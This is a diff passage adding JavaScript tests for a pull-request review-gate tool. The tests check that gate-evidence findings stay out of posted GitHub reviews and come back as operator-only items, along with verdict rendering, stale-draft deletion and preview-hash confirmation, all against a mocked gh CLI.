+      { severity: "medium", angle: "gate-evidence", summary: "flat gate base stale note", judgeDisposition: "act" },
+      { severity: "medium", angle: "correctness", summary: "flat real act finding text", judgeDisposition: "act" },
+    ];
+    const result = await postNoLedgerReview(tempDir, runChild, flat);
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.doesNotMatch(`${posted.body}\n${JSON.stringify(posted.comments ?? [])}`, /flat gate base stale note/);
+    assert.match(`${posted.body}\n${JSON.stringify(posted.comments ?? [])}`, /flat real act finding text/);
+    assert.equal(result.operatorOnly.length, 1);
+    assert.equal(result.operatorOnly[0].summary, "flat gate base stale note");
+  }, { prefix: "dev-loops-upsert-review-flat-operator-only-" });
+});
+
+test("review gate: a round with only a gate-evidence finding and no --findings-summary posts the 0 findings. summary", async () => {
+  await withTempDir(async (tempDir) => {
+    const { runChild, calls } = noLedgerReviewHarness();
+    const result = await postNoLedgerReview(tempDir, runChild, [TOOLING_ACT_ANGLE], { verdict: "clean", findingsSummary: undefined, findingsSeverityCounts: undefined, nextAction: "none — informational review, no re-gate required" });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.match(posted.body, /0 findings\./);
+    assert.doesNotMatch(posted.body, /gate base stale note/);
+    assert.equal(result.operatorOnly.length, 1);
+  }, { prefix: "dev-loops-upsert-review-only-tooling-nosummary-" });
+});
+
+test("review gate: a same-head --submit pending re-run over an own draft still returns the gate-evidence finding as operatorOnly", async () => {
+  await withTempDir(async (tempDir) => {
+    const finding = { severity: "medium", angle: "gate-evidence", summary: "gate base stale note", files: ["src/db.mjs"], line: 3, judgeDisposition: "act" };
+    const { call } = await runHumanStyle(tempDir, { submit: "pending", findings: [finding], ledger: { overallVerdict: "findings_present" }, extra: { interactiveConfirm: false, humanOpenerFile: undefined, judgeSpecSource: "issue" } });
+    const result = await call();
+    assert.equal(result.action, "noop");
+    assert.equal(result.operatorOnly.length, 1);
+  }, { prefix: "dev-loops-upsert-review-pending-operator-only-" });
+});
+
+test("review gate: a stale own pending draft is deleted after the confirm even when an own same-head submitted review is the surface", async () => {
+  await withTempDir(async (tempDir) => {
+    const { ledgerPath, body } = await createReviewGateAndCaptureBody(tempDir, { nextAction: "none — informational review, no re-gate required" });
+    const submitted = seededSubmittedReview({ id: 980, body });
+    const stalePending = { id: 7777, state: "PENDING", commit_id: "def45670000000000000000000000000000000000", user: { login: "gate-bot" }, body: "### Gate review: `review`\n(stale draft)" };
+    const { runChild, calls } = makeGhMock([
+      ...reviewGateFindingSurfaceEntries({ files: null, pendingReviews: [stalePending, submitted], reviews: [submitted], submittedReviews: [submitted] }),
+      { assertArgs: ["api", "-X", "DELETE", "repos/owner/repo/pulls/17/reviews/7777"], stdout: "" },
+    ]);
+    const result = await upsertCheckpointVerdict({
+      repo: "owner/repo", pr: 17, gate: "review", headSha: SINGLE_SURFACE_HEAD, nextAction: "none — informational review, no re-gate required",
+      findingsLedger: ledgerPath, executionMode: "fanout_fanin", submit: "comment",
+    }, { env: runIdFreeEnv({ DEVLOOPS_RUN_ID: "" }), ghCommand: "gh", runChild, repoRoot: tempDir });
+    assert.equal(result.action, "noop");
+    assert.ok(calls.some((c) => c.args.includes("DELETE") && c.args.includes("repos/owner/repo/pulls/17/reviews/7777")), "expected a DELETE of the stale pending draft");
+  }, { prefix: "dev-loops-upsert-review-stale-pending-submitted-" });
+});
+
+for (const { name, submit, opener, expectedAction } of [
+  { name: "pending with an opener", submit: "pending", opener: true, expectedAction: "updated" },
+  { name: "pending without an opener", submit: "pending", opener: false, expectedAction: "noop" },
+  { name: "plain comment", submit: "comment", opener: false, expectedAction: "submitted" },
+]) {
+  test(`--interactive-confirm on ${name} previews with zero writes, binds the hash, and writes only after the previewed hash`, async () => {
+    await withTempDir(async (tempDir) => {
+      const { call, calls } = await runHumanStyle(tempDir, { submit, extra: opener ? {} : { humanOpenerFile: undefined } });
+      const preview = await call();
+      assert.equal(preview.action, "preview");
+      assert.equal(preview.previewSha256, previewHash(submit, preview.previewBody));
+      assert.equal(writeCalls(calls).length, 0);
+      let error;
+      try { await call({ confirmedPreview: "0".repeat(64) }); } catch (e) { error = e; }
+      assert.ok(error, "expected a mismatching hash to be refused, not ignored");
+      assert.match(error.recovery, /rerun without --confirmed-preview/);
+      assert.equal(writeCalls(calls).length, 0);
+      const done = await call({ confirmedPreview: preview.previewSha256 });
+      assert.equal(done.action, expectedAction);
+      assert.equal(writeCalls(calls).length, expectedAction === "noop" ? 0 : 1);
+    }, { prefix: "dev-loops-upsert-preview-every-mode-" });
+  });
+}
+
+test("review gate: a --findings-json gate-evidence act item reaches no digest or act count and returns as operatorOnly", async () => {
+  await withTempDir(async (tempDir) => {
+    const { runChild, calls } = noLedgerReviewHarness();
+    const result = await postNoLedgerReview(tempDir, runChild, [REAL_ACT_ANGLE, TOOLING_ACT_ANGLE]);
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.doesNotMatch(posted.body, /gate base stale note/);
+    assert.match(posted.body, /fix the 1 item this review lists/);
+    assert.equal(result.operatorOnly.length, 1);
+    assert.equal(result.operatorOnly[0].summary, "gate base stale note");
+  }, { prefix: "dev-loops-upsert-review-json-operator-only-" });
+});
+
+test("review gate: a round whose only finding is gate-evidence posts no finding text and a Next action that points at nothing to fix", async () => {
+  await withTempDir(async (tempDir) => {
+    const { runChild, calls } = noLedgerReviewHarness();
+    const result = await postNoLedgerReview(tempDir, runChild, [TOOLING_ACT_ANGLE], { verdict: "clean", findingsSeverityCounts: undefined, nextAction: "none — informational review, no re-gate required" });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.doesNotMatch(posted.body, /gate base stale note/);
+    assert.doesNotMatch(posted.body, /fix the \d+ item/);
+    assert.match(posted.body, /^\*\*Verdict:\*\* clean$/m);
+    assert.match(posted.body, /^\*\*Next action:\*\* no change requested; this review does not approve or block the PR$/m);
+    assert.equal(result.operatorOnly.length, 1);
+  }, { prefix: "dev-loops-upsert-review-only-tooling-" });
+});
+
+test("review gate: a findings_present verdict over only a gate-evidence --findings-json entry posts as clean", async () => {
+  await withTempDir(async (tempDir) => {
+    const { runChild, calls } = noLedgerReviewHarness();
+    const result = await postNoLedgerReview(tempDir, runChild, [TOOLING_ACT_ANGLE], { verdict: "findings_present", findingsSeverityCounts: undefined, nextAction: "none — informational review, no re-gate required" });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.match(posted.body, /^\*\*Verdict:\*\* clean$/m);
+    assert.doesNotMatch(posted.body, /read the findings, none was judged/);
+    assert.equal(result.operatorOnly.length, 1);
+  }, { prefix: "dev-loops-upsert-review-only-tooling-present-" });
+});
+
+test("review gate: a clean correctness section beside a gate-evidence finding posts as clean and keeps the roster", async () => {
+  await withTempDir(async (tempDir) => {
+    const { runChild, calls } = noLedgerReviewHarness();
+    const clean = { angle: "correctness", verdict: "clean", findings: [] };
+    await postNoLedgerReview(tempDir, runChild, [clean, TOOLING_ACT_ANGLE], { verdict: "findings_present", findingsSeverityCounts: undefined, nextAction: "none — informational review, no re-gate required" });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.match(posted.body, /^\*\*Verdict:\*\* clean$/m);
+    assert.match(posted.body, /correctness/);
+  }, { prefix: "dev-loops-upsert-review-clean-angle-tooling-" });
+});
+
+test("review gate: the severity totals and a supplied summary no longer count a dropped gate-evidence finding", async () => {
+  await withTempDir(async (tempDir) => {
+    const { runChild, calls } = noLedgerReviewHarness();
+    await postNoLedgerReview(tempDir, runChild, [REAL_ACT_ANGLE, TOOLING_ACT_ANGLE], { findingsSeverityCounts: { medium: 2 } });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.match(posted.body, /1 angle reviewed; 1 finding /);
+    const only = noLedgerReviewHarness();
+    await postNoLedgerReview(tempDir, only.runChild, [TOOLING_ACT_ANGLE], { verdict: "clean", findingsSummary: "base_stale_integrate_first: no suite ran", findingsSeverityCounts: undefined, nextAction: "none — informational review, no re-gate required" });
+    const onlyPosted = JSON.parse(only.calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.doesNotMatch(onlyPosted.body, /base_stale_integrate_first/);
+    assert.match(onlyPosted.body, /0 findings\./);
+  }, { prefix: "dev-loops-upsert-review-tooling-counts-" });
+});
+
+test("review gate: a ledger whose only finding is gate-evidence renders a coherent verdict and Next action line", async () => {
+  await withTempDir(async (tempDir) => {
+    const ledgerPath = await writeReviewGateLedger(tempDir, [{ severity: "medium", angle: "gate-evidence", summary: "gate base stale note", files: ["src/db.mjs"], line: 3, judgeDisposition: "act" }], { overallVerdict: "findings_present" });
+    const { runChild, calls } = makeGhMock([
+      ...reviewGateFindingSurfaceEntries({ files: null }),
+      { assertArgs: ["api", "-X", "POST", "repos/owner/repo/pulls/17/reviews", "--input", "-"], stdout: '{"id":908,"html_url":"https://github.com/owner/repo/pull/17#pullrequestreview-908"}\n' },
+    ]);
+    const result = await upsertCheckpointVerdict({
+      repo: "owner/repo", pr: 17, gate: "review", headSha: SINGLE_SURFACE_HEAD,
+      nextAction: "none — informational review, no re-gate required",
+      findingsLedger: ledgerPath, judgeSpecSource: "issue", executionMode: "fanout_fanin",
+    }, { env: runIdFreeEnv({ DEVLOOPS_RUN_ID: "" }), ghCommand: "gh", runChild, repoRoot: tempDir });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.match(posted.body, /^\*\*Verdict:\*\* clean$/m);
+    assert.match(posted.body, /^\*\*Next action:\*\* no change requested; this review does not approve or block the PR$/m);
+    assert.doesNotMatch(posted.body, /gate base stale note|read the findings/);
+    assert.equal(result.operatorOnly.length, 1);
+  }, { prefix: "dev-loops-upsert-review-ledger-only-tooling-" });
+});
+
+test("review gate: a gate-evidence finding reaches no inline comment, act count or digest and returns as operatorOnly", async () => {
+  await withTempDir(async (tempDir) => {
+    const at = (summary, line, angle) => ({ severity: "medium", angle, summary, files: ["src/db.mjs"], line, judgeDisposition: "act" });
+    const findings = [at("real act finding text", 2, "correctness"), at("gate base stale note", 3, "gate-evidence")];
+    const ledgerPath = await writeReviewGateLedger(tempDir, findings, { overallVerdict: "findings_present" });
+    const { runChild, calls } = makeGhMock([
+      ...reviewGateFindingSurfaceEntries({ files: [{ filename: "src/db.mjs", patch: SINGLE_SURFACE_PATCH }] }),
+      { assertArgs: ["api", "-X", "POST", "repos/owner/repo/pulls/17/reviews", "--input", "-"], stdout: '{"id":907,"html_url":"https://github.com/owner/repo/pull/17#pullrequestreview-907"}\n' },
+    ]);
+    const result = await upsertCheckpointVerdict({
+      repo: "owner/repo", pr: 17, gate: "review", headSha: SINGLE_SURFACE_HEAD,
+      nextAction: "none — informational review, no re-gate required",
+      findingsLedger: ledgerPath, judgeSpecSource: "issue", executionMode: "fanout_fanin",
+    }, { env: runIdFreeEnv({ DEVLOOPS_RUN_ID: "" }), ghCommand: "gh", runChild, repoRoot: tempDir });
+    const posted = JSON.parse(calls.find((c) => c.args.includes("POST") && c.args.includes("repos/owner/repo/pulls/17/reviews")).stdinText);
+    assert.equal(posted.comments.length, 1);
+    assert.match(posted.comments[0].body, /real act finding text/);
+    assert.doesNotMatch(`${posted.body}\n${posted.comments[0].body}`, /gate base stale note/);
+    assert.match(posted.body, /fix the 1 item this review lists/);
+    assert.match(posted.body, /\*\*Findings summary:\*\* 1 finding/);
+    assert.equal(result.operatorOnly.length, 1);
+    assert.equal(result.operatorOnly[0].summary, "gate base stale note");
+  }, { prefix: "dev-loops-upsert-review-operator-only-" });
+});
 
 test("review gate: an unjudged round puts every locatable finding inline", async () => {
   await withTempDir(async (tempDir) => {
